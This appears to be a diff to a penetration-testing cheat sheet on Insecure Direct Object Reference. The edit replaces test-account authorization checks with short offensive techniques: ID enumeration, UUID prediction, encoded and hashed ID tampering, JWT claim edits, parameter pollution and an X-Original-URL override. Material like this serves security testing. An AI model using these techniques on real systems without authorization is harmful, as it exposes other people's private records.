@@ -37,114 +37,120 @@ Insecure Direct Object Reference occurs when an application accepts an object id
 
 <details open>
 
-<summary>Read Authorization</summary>
+<summary>Sequential ID Enumeration</summary>
 
-{% code title="Compare two test-account objects" overflow="wrap" %}
-```bash
-curl -i 'https://app.example/api/orders/ORDER_A' -b account-a.txt
-curl -i 'https://app.example/api/orders/ORDER_B' -b account-a.txt
+{% code title="Increment integer IDs" overflow="wrap" %}
+```text
+/api/users/1, /api/users/2, /api/users/3...
 ```
 {% endcode %}
 
-ORDER_A belongs to account A; ORDER_B belongs to account B. Compare the returned object, not status alone.
-
-{% code title="Change a query-based reference" overflow="wrap" %}
-```bash
-curl -i --get 'https://app.example/api/invoice' -b account-a.txt --data-urlencode 'invoice_id=INVOICE_B'
+{% code title="Decrement to find other records" overflow="wrap" %}
+```text
+/api/orders/1000 → /api/orders/999
 ```
 {% endcode %}
 
-Check whether the endpoint loads another account's invoice.
-
-{% code title="Check a download reference" overflow="wrap" %}
-```bash
-curl -i 'https://app.example/files/FILE_B/download' -b account-a.txt
+{% code title="Parameter array for batch access" overflow="wrap" %}
+```text
+/api/invoice?id=100&id=101&id=102
 ```
 {% endcode %}
 
-Repeat with direct storage URLs where available; application authorization and storage access can differ.
-
-{% code title="Check unauthenticated access" overflow="wrap" %}
-```bash
-curl -i 'https://app.example/api/orders/ORDER_A'
+{% code title="Body parameter tampering" overflow="wrap" %}
+```text
+Change user_id in request body from own ID to target ID
 ```
 {% endcode %}
-
-An object accessible without a session may be intentionally public; examine its sensitivity and documented visibility.
 
 </details>
 
 <details open>
 
-<summary>Write and Parent-Child Checks</summary>
+<summary>UUID / Non-Sequential</summary>
 
-{% code title="Change an object-owned note" overflow="wrap" %}
-```bash
-curl -i -X PATCH 'https://app.example/api/orders/ORDER_B' -b account-a.txt -H 'Content-Type: application/json' --data '{"note":"idor-marker"}'
-```
-{% endcode %}
-
-Read back with account B to verify the change. A successful status may hide rejection.
-
-{% code title="Swap a nested child object" overflow="wrap" %}
+{% code title="UUIDv1 timestamp prediction" overflow="wrap" %}
 ```text
-GET /api/projects/PROJECT_A/documents/DOCUMENT_B HTTP/1.1
-Host: app.example
-Cookie: session=SESSION_A
+Try UUID v1 — timestamp-based, predictable
 ```
 {% endcode %}
 
-The child must be authorized independently and belong to the selected parent.
-
-{% code title="Change an ownership field" overflow="wrap" %}
-```json
-{"document_id":"DOCUMENT_A","owner_id":"ACCOUNT_B","title":"ownership-marker"}
+{% code title="UUID leakage in responses" overflow="wrap" %}
+```text
+Search for UUIDs in other API responses, JS files, error messages
 ```
 {% endcode %}
 
-Check whether supplied ownership fields override the authenticated account.
-
-{% code title="Compare tenant context and resource ID" overflow="wrap" %}
-```http
-GET /api/tenants/TENANT_A/reports/REPORT_B HTTP/1.1
-Host: app.example
-Cookie: session=SESSION_A
+{% code title="Null UUID test" overflow="wrap" %}
+```text
+00000000-0000-0000-0000-000000000000
 ```
 {% endcode %}
 
-A tenant identifier is not proof that a resource belongs to that tenant.
+{% code title="Adjacent UUID guessing" overflow="wrap" %}
+```text
+Change one character of known UUID
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>Bulk and Alternate Interfaces</summary>
+<summary>Encoded ID Tampering</summary>
 
-{% code title="Request mixed-ownership objects" overflow="wrap" %}
-```json
-{"ids":["ORDER_A","ORDER_B"]}
-```
-{% endcode %}
-
-Bulk endpoints should filter or reject unauthorized objects individually.
-
-{% code title="Check GraphQL object resolution" overflow="wrap" %}
-```graphql
-query { order(id: "ORDER_B") { id note } }
-```
-{% endcode %}
-
-Authorization must apply in resolvers as well as REST routes.
-
-{% code title="Compare authorization by method" overflow="wrap" %}
+{% code title="Base64 encoded ID manipulation" overflow="wrap" %}
 ```text
-GET /api/orders/ORDER_B
-PATCH /api/orders/ORDER_B
-HEAD /api/orders/ORDER_B
+Base64 decode ID → modify → re-encode
 ```
 {% endcode %}
 
-Use meaningful operations and inspect effects. Different handlers sometimes apply inconsistent checks.
+{% code title="Hex encoded ID manipulation" overflow="wrap" %}
+```text
+Hex decode ID → modify → re-encode
+```
+{% endcode %}
+
+{% code title="Hashed ID prediction" overflow="wrap" %}
+```text
+MD5/SHA hash of sequential integers
+```
+{% endcode %}
+
+{% code title="JWT-based IDOR" overflow="wrap" %}
+```text
+JWT payload sub claim modification
+```
+{% endcode %}
 
 </details>
 
+<details open>
+
+<summary>HTTP Parameter Pollution</summary>
+
+{% code title="Duplicate parameter — server may use last" overflow="wrap" %}
+```text
+?user_id=123&user_id=456
+```
+{% endcode %}
+
+{% code title="Array parameter injection" overflow="wrap" %}
+```text
+?user_id[]=123&user_id[]=456
+```
+{% endcode %}
+
+{% code title="Method-specific parameter priority" overflow="wrap" %}
+```text
+Change GET param and POST body to different IDs
+```
+{% endcode %}
+
+{% code title="URL override header IDOR" overflow="wrap" %}
+```text
+X-Original-URL: /api/admin/users/1
+```
+{% endcode %}
+
+</details>
